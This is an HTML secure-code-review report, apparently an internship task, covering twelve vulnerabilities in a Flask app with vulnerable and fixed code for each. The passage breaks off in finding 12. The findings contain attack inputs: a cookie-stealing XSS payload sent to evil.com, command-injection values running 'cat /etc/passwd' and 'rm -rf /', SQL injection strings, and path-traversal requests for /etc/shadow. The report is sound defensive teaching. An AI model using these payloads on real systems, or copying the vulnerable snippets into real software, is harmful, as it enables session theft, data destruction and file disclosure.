@@ -1,0 +1,758 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>Secure Code Review Report | Saad Lodhi — CodeAlpha</title>
+<style>
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  :root {
+    --bg:      #0d0f14;
+    --surface: #13161e;
+    --card:    #1a1e29;
+    --border:  #252a38;
+    --text:    #e2e8f0;
+    --muted:   #64748b;
+    --accent:  #4f8ef7;
+    --green:   #22c55e;
+    --red:     #ef4444;
+    --yellow:  #f59e0b;
+    --orange:  #f97316;
+    --purple:  #a78bfa;
+    --radius:  10px;
+  }
+
+  html { scroll-behavior: smooth; }
+  body {
+    font-family: 'Segoe UI', system-ui, sans-serif;
+    background: var(--bg); color: var(--text);
+    line-height: 1.7; font-size: 15px;
+  }
+  ::-webkit-scrollbar { width: 5px; }
+  ::-webkit-scrollbar-track { background: var(--bg); }
+  ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+  code, pre { font-family: 'Consolas', 'Courier New', monospace; }
+
+  /* ── NAV ── */
+  nav {
+    position: sticky; top: 0; z-index: 100;
+    background: rgba(13,15,20,.93); backdrop-filter: blur(12px);
+    border-bottom: 1px solid var(--border);
+    padding: 0 32px; height: 54px;
+    display: flex; align-items: center; justify-content: space-between;
+  }
+  .nav-logo { font-weight: 700; font-size: .95rem; display: flex; align-items: center; gap: 8px; }
+  .nav-dot   { width: 8px; height: 8px; border-radius: 50%; background: var(--red); }
+  .nav-links { display: flex; gap: 4px; }
+  .nav-links a {
+    color: var(--muted); font-size: .8rem; padding: 5px 10px;
+    border-radius: 6px; text-decoration: none; transition: all .2s;
+  }
+  .nav-links a:hover { color: var(--text); background: var(--card); }
+  .nav-by { font-size: .75rem; color: var(--muted); }
+
+  /* ── PROGRESS ── */
+  #pbar { position: fixed; top: 0; left: 0; height: 3px; width: 0%;
+          background: linear-gradient(90deg, var(--red), var(--orange));
+          z-index: 9999; transition: width .1s; }
+
+  /* ── HERO ── */
+  .hero {
+    background: radial-gradient(ellipse 70% 60% at 50% 0%,
+      rgba(239,68,68,.1) 0%, transparent 70%);
+    padding: 72px 32px 60px; text-align: center;
+  }
+  .hero-label {
+    display: inline-block; border: 1px solid var(--border);
+    border-radius: 20px; padding: 4px 14px; font-size: .75rem;
+    color: var(--muted); margin-bottom: 24px;
+  }
+  .hero-label span { color: var(--accent); }
+  .hero h1 { font-size: clamp(1.8rem,4vw,2.8rem); font-weight: 800;
+              letter-spacing: -.02em; margin-bottom: 16px; }
+  .hero h1 em { font-style: normal; color: var(--red); }
+  .hero p { color: var(--muted); max-width: 560px; margin: 0 auto 36px; }
+
+  /* meta strip */
+  .meta-strip {
+    display: flex; flex-wrap: wrap; justify-content: center; gap: 24px;
+    margin-top: 8px;
+  }
+  .meta-item { text-align: center; }
+  .meta-item .val { font-size: 1.4rem; font-weight: 700; }
+  .meta-item .lbl { font-size: .72rem; color: var(--muted); margin-top: 2px; }
+  .c-red    { color: var(--red);    }
+  .c-orange { color: var(--orange); }
+  .c-yellow { color: var(--yellow); }
+  .c-green  { color: var(--green);  }
+  .c-accent { color: var(--accent); }
+
+  /* ── LAYOUT ── */
+  .wrap { max-width: 940px; margin: 0 auto; padding: 0 24px; }
+  .section { padding: 64px 0; }
+  .section-label {
+    font-size: .7rem; font-weight: 700; letter-spacing: .1em;
+    text-transform: uppercase; color: var(--accent); margin-bottom: 8px;
+  }
+  .section h2 { font-size: 1.6rem; font-weight: 700; margin-bottom: 10px; }
+  .section .sub { color: var(--muted); margin-bottom: 32px; font-size: .92rem; }
+  hr.div {
+    border: none; height: 1px;
+    background: linear-gradient(90deg, transparent, var(--border), transparent);
+    margin: 0 24px;
+  }
+
+  /* ── CARDS ── */
+  .card {
+    background: var(--card); border: 1px solid var(--border);
+    border-radius: var(--radius); padding: 22px 24px; margin-bottom: 14px;
+  }
+  .two-col { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+
+  /* ── SEVERITY BADGE ── */
+  .badge {
+    display: inline-block; font-size: .68rem; font-weight: 700;
+    letter-spacing: .06em; text-transform: uppercase;
+    padding: 2px 9px; border-radius: 4px;
+  }
+  .sev-high   { background: rgba(239,68,68,.15);  color: var(--red);    border: 1px solid rgba(239,68,68,.3); }
+  .sev-medium { background: rgba(249,115,22,.15); color: var(--orange); border: 1px solid rgba(249,115,22,.3); }
+  .sev-low    { background: rgba(245,158,11,.15); color: var(--yellow); border: 1px solid rgba(245,158,11,.3); }
+  .sev-fixed  { background: rgba(34,197,94,.12);  color: var(--green);  border: 1px solid rgba(34,197,94,.3); }
+  .sev-info   { background: rgba(79,142,247,.1);  color: var(--accent); border: 1px solid rgba(79,142,247,.3); }
+
+  /* ── VULN CARD ── */
+  .vuln-card {
+    background: var(--card); border: 1px solid var(--border);
+    border-radius: var(--radius); margin-bottom: 20px; overflow: hidden;
+  }
+  .vuln-header {
+    padding: 16px 20px; border-bottom: 1px solid var(--border);
+    display: flex; align-items: center; gap: 12px; flex-wrap: wrap;
+  }
+  .vuln-num {
+    width: 28px; height: 28px; border-radius: 50%; flex-shrink: 0;
+    background: var(--surface); border: 1px solid var(--border);
+    display: flex; align-items: center; justify-content: center;
+    font-size: .78rem; font-weight: 700; color: var(--muted);
+  }
+  .vuln-title { font-weight: 700; font-size: .97rem; flex: 1; }
+  .vuln-body  { padding: 18px 20px; }
+  .vuln-body p { font-size: .88rem; color: var(--muted); margin-bottom: 14px; line-height: 1.7; }
+
+  /* code blocks */
+  .code-label {
+    font-size: .68rem; font-weight: 700; letter-spacing: .07em;
+    text-transform: uppercase; margin-bottom: 6px; margin-top: 14px;
+  }
+  .code-label.bad  { color: var(--red);   }
+  .code-label.good { color: var(--green); }
+  pre {
+    border-radius: 8px; padding: 14px 16px; font-size: .8rem;
+    line-height: 1.7; overflow-x: auto; margin-bottom: 4px;
+  }
+  pre.bad-code  { background: rgba(239,68,68,.06); border: 1px solid rgba(239,68,68,.2); }
+  pre.good-code { background: rgba(34,197,94,.05); border: 1px solid rgba(34,197,94,.2); }
+  .cmt  { color: var(--muted); }
+  .kw   { color: #c792ea; }
+  .fn   { color: #82aaff; }
+  .str  { color: #c3e88d; }
+  .num  { color: #f78c6c; }
+  .dec  { color: #ffcb6b; }
+
+  /* impact / fix row */
+  .detail-row {
+    display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-top: 14px;
+  }
+  .detail-box {
+    border-radius: 8px; padding: 12px 14px; font-size: .83rem; line-height: 1.6;
+  }
+  .detail-box h4 { font-size: .75rem; font-weight: 700; letter-spacing: .06em;
+                   text-transform: uppercase; margin-bottom: 6px; }
+  .detail-impact { background: rgba(239,68,68,.06); border: 1px solid rgba(239,68,68,.18); }
+  .detail-impact h4 { color: var(--red); }
+  .detail-fix    { background: rgba(34,197,94,.05); border: 1px solid rgba(34,197,94,.18); }
+  .detail-fix h4 { color: var(--green); }
+
+  /* CWE tag */
+  .cwe-tag {
+    font-size: .7rem; background: var(--surface); border: 1px solid var(--border);
+    border-radius: 4px; padding: 1px 8px; color: var(--purple); margin-left: auto;
+  }
+
+  /* ── SUMMARY TABLE ── */
+  table { width: 100%; border-collapse: collapse; font-size: .87rem; }
+  th {
+    background: var(--surface); color: var(--muted); font-size: .72rem;
+    font-weight: 700; letter-spacing: .07em; text-transform: uppercase;
+    padding: 10px 14px; text-align: left; border-bottom: 1px solid var(--border);
+  }
+  td {
+    padding: 12px 14px; border-bottom: 1px solid var(--border);
+    vertical-align: middle;
+  }
+  tr:last-child td { border-bottom: none; }
+  tr:hover td { background: rgba(255,255,255,.02); }
+
+  /* ── TOOLS SECTION ── */
+  .tool-card {
+    background: var(--card); border: 1px solid var(--border);
+    border-radius: var(--radius); padding: 18px 20px;
+  }
+  .tool-card h4 { font-weight: 600; margin-bottom: 6px; }
+  .tool-card p  { font-size: .85rem; color: var(--muted); margin-bottom: 10px; }
+  .tool-cmd {
+    background: var(--surface); border: 1px solid var(--border);
+    border-radius: 6px; padding: 8px 12px; font-family: monospace;
+    font-size: .8rem; color: var(--accent);
+  }
+
+  /* ── RESULT BOX ── */
+  .result-grid {
+    display: grid; grid-template-columns: repeat(auto-fit, minmax(160px, 1fr));
+    gap: 14px; margin-bottom: 28px;
+  }
+  .result-box {
+    background: var(--card); border: 1px solid var(--border);
+    border-radius: var(--radius); padding: 18px; text-align: center;
+  }
+  .result-box .r-num { font-size: 2rem; font-weight: 800; line-height: 1; }
+  .result-box .r-lbl { font-size: .75rem; color: var(--muted); margin-top: 4px; }
+
+  /* ── FOOTER ── */
+  footer {
+    background: var(--surface); border-top: 1px solid var(--border);
+    text-align: center; padding: 28px; font-size: .82rem; color: var(--muted);
+    margin-top: 80px;
+  }
+  footer strong { color: var(--text); }
+
+  @media(max-width:640px) {
+    nav { padding: 0 16px; }
+    .nav-links { display: none; }
+    .two-col { grid-template-columns: 1fr; }
+    .detail-row { grid-template-columns: 1fr; }
+  }
+</style>
+</head>
+<body>
+<div id="pbar"></div>
+
+<!-- NAV -->
+<nav>
+  <div class="nav-logo"><div class="nav-dot"></div> Secure Code Review</div>
+  <div class="nav-links">
+    <a href="#overview">Overview</a>
+    <a href="#findings">Findings</a>
+    <a href="#summary">Summary</a>
+    <a href="#tools">Tools</a>
+    <a href="#conclusion">Conclusion</a>
+  </div>
+  <div class="nav-by">Saad Lodhi</div>
+</nav>
+
+<!-- HERO -->
+<div class="hero">
+  <div class="hero-label">CodeAlpha Internship &nbsp;·&nbsp; <span>Task 3</span> &nbsp;·&nbsp; Secure Coding Review</div>
+  <h1>Security Audit Report<br/><em>Python Flask Application</em></h1>
+  <p>Manual code review + Bandit static analysis performed on a Python Flask web application.
+     12 vulnerabilities found, classified, and remediated.</p>
+  <div class="meta-strip">
+    <div class="meta-item"><div class="val c-accent">Python / Flask</div><div class="lbl">Target Language</div></div>
+    <div class="meta-item"><div class="val c-red">2</div><div class="lbl">HIGH severity</div></div>
+    <div class="meta-item"><div class="val c-orange">5</div><div class="lbl">MEDIUM severity</div></div>
+    <div class="meta-item"><div class="val c-yellow">5</div><div class="lbl">LOW severity</div></div>
+    <div class="meta-item"><div class="val c-green">12/12</div><div class="lbl">Fixed</div></div>
+    <div class="meta-item"><div class="val c-accent">Bandit + Manual</div><div class="lbl">Method</div></div>
+  </div>
+</div>
+
+<hr class="div"/>
+
+<!-- OVERVIEW -->
+<div class="wrap">
+<section class="section" id="overview">
+  <div class="section-label">Section 01</div>
+  <h2>Audit Overview</h2>
+  <p class="sub">Scope, methodology, and environment details for this review.</p>
+
+  <div class="two-col">
+    <div class="card">
+      <p style="font-size:.75rem;font-weight:700;letter-spacing:.06em;text-transform:uppercase;color:var(--muted);margin-bottom:12px;">Audit Details</p>
+      <table>
+        <tr><td style="color:var(--muted);width:130px">Auditor</td><td><strong>Saad Lodhi</strong></td></tr>
+        <tr><td style="color:var(--muted)">Internship</td><td>CodeAlpha — Task 3</td></tr>
+        <tr><td style="color:var(--muted)">Target</td><td>vulnerable_app.py (Flask)</td></tr>
+        <tr><td style="color:var(--muted)">Language</td><td>Python 3.12</td></tr>
+        <tr><td style="color:var(--muted)">Framework</td><td>Flask 3.x</td></tr>
+        <tr><td style="color:var(--muted)">Lines of Code</td><td>~170 (vulnerable version)</td></tr>
+      </table>
+    </div>
+    <div class="card">
+      <p style="font-size:.75rem;font-weight:700;letter-spacing:.06em;text-transform:uppercase;color:var(--muted);margin-bottom:12px;">Methodology</p>
+      <table>
+        <tr><td style="color:var(--muted);width:130px">Static Analysis</td><td>Bandit v1.9.4</td></tr>
+        <tr><td style="color:var(--muted)">Manual Review</td><td>Line-by-line inspection</td></tr>
+        <tr><td style="color:var(--muted)">Classification</td><td>OWASP Top 10 2021</td></tr>
+        <tr><td style="color:var(--muted)">CWE References</td><td>MITRE CWE Database</td></tr>
+        <tr><td style="color:var(--muted)">Fixed Version</td><td>secure_app.py</td></tr>
+        <tr><td style="color:var(--muted)">Verification</td><td>Bandit re-scan — 0 HIGH/MEDIUM</td></tr>
+      </table>
+    </div>
+  </div>
+</section>
+</div>
+
+<hr class="div"/>
+
+<!-- FINDINGS -->
+<div class="wrap">
+<section class="section" id="findings">
+  <div class="section-label">Section 02</div>
+  <h2>Vulnerability Findings</h2>
+  <p class="sub">12 vulnerabilities identified — each with root cause, impact, and the exact code fix.</p>
+
+  <!-- V1 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">01</div>
+      <div class="vuln-title">SQL Injection — Login Endpoint</div>
+      <span class="badge sev-high">HIGH</span>
+      <span class="cwe-tag">CWE-89</span>
+    </div>
+    <div class="vuln-body">
+      <p>User-supplied username and password are concatenated directly into a SQL string. An attacker can input <code>' OR '1'='1</code> to bypass authentication entirely, or <code>'; DROP TABLE users; --</code> to destroy the database.</p>
+      <div class="code-label bad">❌ Vulnerable Code (Line 52)</div>
+      <pre class="bad-code"><span class="cmt"># User input goes straight into the SQL string</span>
+query = <span class="str">"SELECT * FROM users WHERE username='"</span> + username + <span class="str">"' AND password='"</span> + password + <span class="str">"'"</span>
+cursor.execute(query)</pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code"><span class="cmt"># Parameterized query — input is always treated as data, never as SQL</span>
+cursor.execute(
+    <span class="str">"SELECT id, username, password_hash, role FROM users WHERE username = ?"</span>,
+    (username,)
+)</pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact">
+          <h4>Impact</h4>
+          Full database read/write, authentication bypass, data destruction, potential server compromise.
+        </div>
+        <div class="detail-box detail-fix">
+          <h4>Fix</h4>
+          Use parameterized queries (? placeholders). The DB driver handles escaping — injection becomes structurally impossible.
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V2 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">02</div>
+      <div class="vuln-title">Cross-Site Scripting (XSS) — Search Endpoint</div>
+      <span class="badge sev-high">HIGH</span>
+      <span class="cwe-tag">CWE-79</span>
+    </div>
+    <div class="vuln-body">
+      <p>The search query parameter is inserted into HTML without any escaping. An attacker can inject <code>&lt;script&gt;document.location='http://evil.com/?c='+document.cookie&lt;/script&gt;</code> to steal any visitor's session cookie, redirect users, or deface the page.</p>
+      <div class="code-label bad">❌ Vulnerable Code (Line 68)</div>
+      <pre class="bad-code"><span class="cmt"># Raw user input goes directly into HTML string</span>
+html = <span class="str">"&lt;h2&gt;Search Results for: "</span> + query + <span class="str">"&lt;/h2&gt;"</span>
+<span class="kw">return</span> render_template_string(html)</pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code"><span class="cmt"># escape() converts &lt; &gt; &amp; " ' into HTML entities — browser renders text, not script</span>
+safe_query = escape(query)
+<span class="kw">return</span> render_template_string(<span class="str">"&lt;h2&gt;Results for: {{ safe_query }}&lt;/h2&gt;"</span>, safe_query=safe_query)</pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact">
+          <h4>Impact</h4>
+          Session hijacking, credential theft, user redirection, page defacement, malware distribution.
+        </div>
+        <div class="detail-box detail-fix">
+          <h4>Fix</h4>
+          Escape all user input before rendering in HTML using <code>markupsafe.escape()</code>. Use Jinja2 template variables ({{ }}) which auto-escape by default.
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V3 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">03</div>
+      <div class="vuln-title">Command Injection — Ping Endpoint</div>
+      <span class="badge sev-high">HIGH</span>
+      <span class="cwe-tag">CWE-78</span>
+    </div>
+    <div class="vuln-body">
+      <p>User input is passed to <code>subprocess</code> with <code>shell=True</code>, meaning input goes through the OS shell interpreter. An attacker can input <code>8.8.8.8; cat /etc/passwd</code> or <code>8.8.8.8; rm -rf /</code>.</p>
+      <div class="code-label bad">❌ Vulnerable Code (Line 87)</div>
+      <pre class="bad-code"><span class="cmt"># shell=True + user input = command injection</span>
+result = subprocess.check_output(<span class="str">"ping -c 1 "</span> + host, shell=<span class="kw">True</span>)</pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code"><span class="cmt"># Whitelist validation + shell=False + list argument bypasses the shell entirely</span>
+<span class="kw">if not</span> re.match(<span class="str">r"^[a-zA-Z0-9.\-]{1,253}$"</span>, host):
+    <span class="kw">return</span> <span class="str">"Invalid hostname"</span>, <span class="num">400</span>
+result = subprocess.check_output([<span class="str">"ping"</span>, <span class="str">"-c"</span>, <span class="str">"1"</span>, host], shell=<span class="kw">False</span>, timeout=<span class="num">5</span>)</pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact">
+          <h4>Impact</h4>
+          Full remote code execution. Attacker can read, modify, delete any file or install backdoors.
+        </div>
+        <div class="detail-box detail-fix">
+          <h4>Fix</h4>
+          Never use <code>shell=True</code> with user input. Pass commands as a list. Validate input against a strict whitelist regex before processing.
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V4 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">04</div>
+      <div class="vuln-title">Path Traversal — File Read Endpoint</div>
+      <span class="badge sev-medium">MEDIUM</span>
+      <span class="cwe-tag">CWE-22</span>
+    </div>
+    <div class="vuln-body">
+      <p>The filename parameter is concatenated to a base path with no validation. An attacker can request <code>?file=../../etc/passwd</code> or <code>?file=../../etc/shadow</code> to read any file the server process has access to.</p>
+      <div class="code-label bad">❌ Vulnerable Code</div>
+      <pre class="bad-code"><span class="cmt"># No path validation — ../../ sequences traverse out of intended directory</span>
+<span class="kw">with</span> <span class="fn">open</span>(<span class="str">"files/"</span> + filename, <span class="str">"r"</span>) <span class="kw">as</span> f:</pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code">ALLOWED_DIR = os.path.abspath(<span class="str">"files"</span>)
+requested   = os.path.abspath(os.path.join(ALLOWED_DIR, filename))
+<span class="cmt"># Verify the resolved path is still inside the allowed directory</span>
+<span class="kw">if not</span> requested.startswith(ALLOWED_DIR + os.sep):
+    <span class="kw">return</span> <span class="str">"Access denied"</span>, <span class="num">403</span></pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact"><h4>Impact</h4>Arbitrary file read — credentials, private keys, config files, source code.</div>
+        <div class="detail-box detail-fix"><h4>Fix</h4>Resolve the absolute path and verify it starts within the allowed directory. <code>os.path.abspath()</code> collapses all <code>../</code> sequences.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V5 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">05</div>
+      <div class="vuln-title">Insecure Password Hashing — MD5</div>
+      <span class="badge sev-high">HIGH</span>
+      <span class="cwe-tag">CWE-327</span>
+    </div>
+    <div class="vuln-body">
+      <p>MD5 is cryptographically broken. It has no salt (same password always produces same hash), no work factor (can compute billions of hashes per second on a GPU), and rainbow tables exist for billions of common passwords.</p>
+      <div class="code-label bad">❌ Vulnerable Code</div>
+      <pre class="bad-code"><span class="kw">return</span> hashlib.<span class="fn">md5</span>(password.encode()).<span class="fn">hexdigest</span>()  <span class="cmt"># broken, unsalted, fast</span></pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code"><span class="kw">import</span> bcrypt
+<span class="cmt"># bcrypt is slow by design — 2^12 rounds, auto-salted, purpose-built for passwords</span>
+<span class="kw">return</span> bcrypt.<span class="fn">hashpw</span>(password.encode(), bcrypt.<span class="fn">gensalt</span>(rounds=<span class="num">12</span>))</pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact"><h4>Impact</h4>If the database is breached, MD5 hashes can be cracked in seconds. bcrypt hashes would take years.</div>
+        <div class="detail-box detail-fix"><h4>Fix</h4>Use <code>bcrypt</code>, <code>argon2</code>, or <code>scrypt</code>. Never use MD5/SHA1/SHA256 for password storage — they're designed to be fast, which is the opposite of what you want.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V6 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">06</div>
+      <div class="vuln-title">Insecure Deserialization — pickle.loads()</div>
+      <span class="badge sev-high">HIGH</span>
+      <span class="cwe-tag">CWE-502</span>
+    </div>
+    <div class="vuln-body">
+      <p>Python's <code>pickle</code> can embed arbitrary code in serialized data. When <code>pickle.loads()</code> is called on attacker-controlled input, the attacker achieves Remote Code Execution — no further steps needed.</p>
+      <div class="code-label bad">❌ Vulnerable Code</div>
+      <pre class="bad-code"><span class="cmt"># This can execute ANY code the attacker embeds in the data</span>
+profile = pickle.<span class="fn">loads</span>(data.encode(<span class="str">"latin1"</span>))</pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code"><span class="kw">import</span> json
+<span class="cmt"># JSON is data-only — it cannot carry executable code</span>
+profile = json.<span class="fn">loads</span>(raw)
+<span class="cmt"># Validate structure and whitelist allowed keys</span>
+profile = {k: <span class="fn">str</span>(v) <span class="kw">for</span> k, v <span class="kw">in</span> profile.items() <span class="kw">if</span> k <span class="kw">in</span> allowed_keys}</pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact"><h4>Impact</h4>Immediate Remote Code Execution. Attacker can run any OS command with the privileges of the web server process.</div>
+        <div class="detail-box detail-fix"><h4>Fix</h4>Never deserialize untrusted data with <code>pickle</code>. Use <code>json</code> instead — it is a data format, not a code execution format.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V7 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">07</div>
+      <div class="vuln-title">Hardcoded Secret Key & Credentials</div>
+      <span class="badge sev-medium">MEDIUM</span>
+      <span class="cwe-tag">CWE-259</span>
+    </div>
+    <div class="vuln-body">
+      <p>The Flask secret key and database credentials are hardcoded in the source file. Anyone with access to the repository (commits, forks, accidental public push) gets the credentials and can forge session cookies.</p>
+      <div class="code-label bad">❌ Vulnerable Code</div>
+      <pre class="bad-code">app.secret_key = <span class="str">"admin123"</span>
+DB_PASSWORD    = <span class="str">"password123"</span></pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code"><span class="cmt"># Load from environment — never stored in source code</span>
+app.secret_key = os.environ.get(<span class="str">"FLASK_SECRET_KEY"</span>) <span class="kw">or</span> secrets.<span class="fn">token_hex</span>(<span class="num">32</span>)
+DB_PASSWORD    = os.environ.get(<span class="str">"DB_PASSWORD"</span>, <span class="str">""</span>)</pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact"><h4>Impact</h4>Session cookie forgery (login as any user), database access with root credentials.</div>
+        <div class="detail-box detail-fix"><h4>Fix</h4>Store secrets in environment variables or a secrets manager. Use <code>.env</code> files locally (add to <code>.gitignore</code>). Never commit credentials to version control.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V8 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">08</div>
+      <div class="vuln-title">Debug Mode Enabled in Production</div>
+      <span class="badge sev-medium">MEDIUM</span>
+      <span class="cwe-tag">CWE-94</span>
+    </div>
+    <div class="vuln-body">
+      <p>Flask's debug mode activates the Werkzeug interactive debugger. Any unhandled exception shows a full stack trace AND an interactive Python console in the browser — this is Remote Code Execution by design.</p>
+      <div class="code-label bad">❌ Vulnerable Code</div>
+      <pre class="bad-code">app.run(debug=<span class="kw">True</span>, host=<span class="str">"0.0.0.0"</span>)  <span class="cmt"># interactive debugger exposed to all interfaces</span></pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code">app.run(debug=<span class="kw">False</span>, host=<span class="str">"127.0.0.1"</span>, port=<span class="num">5000</span>)
+<span class="cmt"># Use gunicorn or uWSGI in production — never Flask's dev server</span></pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact"><h4>Impact</h4>Full Remote Code Execution via the interactive Werkzeug debugger accessible to any user who triggers an error.</div>
+        <div class="detail-box detail-fix"><h4>Fix</h4>Always set <code>debug=False</code> in production. Bind to <code>127.0.0.1</code>, not <code>0.0.0.0</code>. Use a production WSGI server (gunicorn, uWSGI).</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V9 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">09</div>
+      <div class="vuln-title">Sensitive Data Exposure in Error Responses</div>
+      <span class="badge sev-medium">MEDIUM</span>
+      <span class="cwe-tag">CWE-209</span>
+    </div>
+    <div class="vuln-body">
+      <p>Exceptions are returned directly to the client including stack traces, database schema info, internal file paths, and Python version. This gives attackers a detailed map of the application internals.</p>
+      <div class="code-label bad">❌ Vulnerable Code</div>
+      <pre class="bad-code"><span class="kw">except</span> Exception <span class="kw">as</span> e:
+    <span class="kw">return</span> <span class="str">"Error: "</span> + <span class="fn">str</span>(e), <span class="num">500</span>  <span class="cmt"># full exception detail sent to client</span></pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code"><span class="kw">except</span> Exception <span class="kw">as</span> e:
+    logging.<span class="fn">error</span>(<span class="str">"Error fetching user %s: %s"</span>, user_id, e)  <span class="cmt"># log internally</span>
+    <span class="kw">return</span> <span class="str">"An error occurred"</span>, <span class="num">500</span>  <span class="cmt"># generic message to client</span></pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact"><h4>Impact</h4>Reveals internal paths, DB structure, library versions, and code logic — accelerates further attacks.</div>
+        <div class="detail-box detail-fix"><h4>Fix</h4>Log detailed errors internally with <code>logging</code>. Return only generic messages to clients. Never expose stack traces to users.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V10 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">10</div>
+      <div class="vuln-title">Missing CSRF Protection</div>
+      <span class="badge sev-medium">MEDIUM</span>
+      <span class="cwe-tag">CWE-352</span>
+    </div>
+    <div class="vuln-body">
+      <p>The money transfer endpoint accepts POST requests from any origin with no token validation. An attacker's page can silently POST to this endpoint if the victim is logged in, triggering unauthorized transfers.</p>
+      <div class="code-label bad">❌ Vulnerable Code</div>
+      <pre class="bad-code"><span class="dec">@app.route</span>(<span class="str">"/transfer"</span>, methods=[<span class="str">"POST"</span>])
+<span class="kw">def</span> <span class="fn">transfer_money</span>():
+    amount = request.form[<span class="str">"amount"</span>]  <span class="cmt"># no origin or token check</span></pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code">session[<span class="str">"csrf_token"</span>] = secrets.<span class="fn">token_hex</span>(<span class="num">32</span>)  <span class="cmt"># store in session on GET</span>
+<span class="cmt"># On POST — verify submitted token matches session token</span>
+<span class="kw">if not</span> secrets.<span class="fn">compare_digest</span>(submitted_token, session.get(<span class="str">"csrf_token"</span>, <span class="str">""</span>)):
+    <span class="fn">abort</span>(<span class="num">403</span>)</pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact"><h4>Impact</h4>Any website can trigger state-changing actions on behalf of logged-in users without their knowledge.</div>
+        <div class="detail-box detail-fix"><h4>Fix</h4>Include a random CSRF token in every form. Validate it on the server before processing. Use <code>secrets.compare_digest()</code> for timing-safe comparison.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V11 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">11</div>
+      <div class="vuln-title">Missing Authentication on Admin Endpoint</div>
+      <span class="badge sev-high">HIGH</span>
+      <span class="cwe-tag">CWE-306</span>
+    </div>
+    <div class="vuln-body">
+      <p>The <code>/admin/users</code> route has no authentication check. Any anonymous user who guesses or discovers the URL can access the full user database including password hashes, emails, and all account data.</p>
+      <div class="code-label bad">❌ Vulnerable Code</div>
+      <pre class="bad-code"><span class="dec">@app.route</span>(<span class="str">"/admin/users"</span>)
+<span class="kw">def</span> <span class="fn">admin_users</span>():  <span class="cmt"># no login check — anyone can access this</span>
+    cursor.execute(<span class="str">"SELECT * FROM users"</span>)</pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code"><span class="dec">@app.route</span>(<span class="str">"/admin/users"</span>)
+<span class="dec">@admin_required</span>  <span class="cmt"># decorator checks session role before function runs</span>
+<span class="kw">def</span> <span class="fn">admin_users</span>():
+    cursor.execute(<span class="str">"SELECT id, username, email, role FROM users"</span>)  <span class="cmt"># no password hash</span></pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact"><h4>Impact</h4>Full user data exposure to any unauthenticated visitor. Password hashes exposed for offline cracking.</div>
+        <div class="detail-box detail-fix"><h4>Fix</h4>Add authentication and role checks on every protected route using a decorator. Return only non-sensitive fields — never include password hashes in responses.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- V12 -->
+  <div class="vuln-card">
+    <div class="vuln-header">
+      <div class="vuln-num">12</div>
+      <div class="vuln-title">Server Bound to All Interfaces (0.0.0.0)</div>
+      <span class="badge sev-low">LOW</span>
+      <span class="cwe-tag">CWE-605</span>
+    </div>
+    <div class="vuln-body">
+      <p>Binding to <code>0.0.0.0</code> exposes the application on all network interfaces including external ones. Combined with debug mode this creates a directly exploitable RCE endpoint reachable from the network.</p>
+      <div class="code-label bad">❌ Vulnerable Code</div>
+      <pre class="bad-code">app.run(debug=<span class="kw">True</span>, host=<span class="str">"0.0.0.0"</span>)  <span class="cmt"># exposed on every interface</span></pre>
+      <div class="code-label good">✅ Fixed Code</div>
+      <pre class="good-code">app.run(debug=<span class="kw">False</span>, host=<span class="str">"127.0.0.1"</span>)  <span class="cmt"># loopback only — use a reverse proxy in front</span></pre>
+      <div class="detail-row">
+        <div class="detail-box detail-impact"><h4>Impact</h4>Direct network access to the application and its debug interface from any host on the network.</div>
